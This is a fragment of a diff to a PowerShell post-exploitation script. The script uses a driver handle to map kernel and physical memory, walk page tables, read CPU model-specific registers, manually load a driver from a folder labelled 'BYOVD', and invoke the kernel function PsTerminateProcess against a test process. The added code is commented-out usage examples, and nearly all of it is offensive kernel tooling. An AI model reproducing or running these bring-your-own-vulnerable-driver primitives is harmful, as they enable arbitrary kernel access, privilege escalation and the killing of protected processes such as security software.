-    $BindRet = Map-KernelAddress -Handle $hFile -TargetVA $TargetVA
-    [Marshal]::ReadInt16($BindRet.Pointer)
-    UnMap-KernelAddress -BindResult $BindRet
+    #[Int64]$TargetVA = (Get-NtBuildNumber).VA
+    #$BindRet = Map-KernelAddress -Handle $hFile -TargetVA $TargetVA
+    #[Marshal]::ReadInt16($BindRet.Pointer)
+    #UnMap-KernelAddress -BindResult $BindRet
+
+    # Parse object directory
+    #Parse-ObjectDirectory -Handle $hFile
+
+    # Read kernel VA & map PA -> user VA
+    # $ntVA = [Int64](Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    # $pa   = (Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntVA).PhysicalAddress
+    # $view = Map-PhysicalMemoryView -Handle $hFile -PhysicalAddress ([Int64]$pa) -Size 4096
+    # Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $view.MappedUserAddress
+
+    # Read process / VA / PA / page-table walk
+    # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
+    # (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$pt.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
+
+    # CPUID, MSRs & KPCR/IDT/GDT/TSS
+    # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
+    # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
+    # $gs    = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101).Value
+
+    # Manual driver mapping (AdvCare)
+    # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
+
+    # Terminate test Notepad process via PsTerminateProcess
+    # $psTerminate = Resolve-SymbolRva -FunctionName PsTerminateProcess
+    # $ntBase      = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    # $proc        = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
+    # $eProc       = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
+    # if ($ntBase -ne 0 -and $eProc -ne 0) {
+    #     $funcVA  = [Int64]$ntBase + [Int64]$psTerminate
+    #     $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
+    #     Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
+    # }
 }
 finally {
   Release-IntPtr $hFile -Method NtHandle
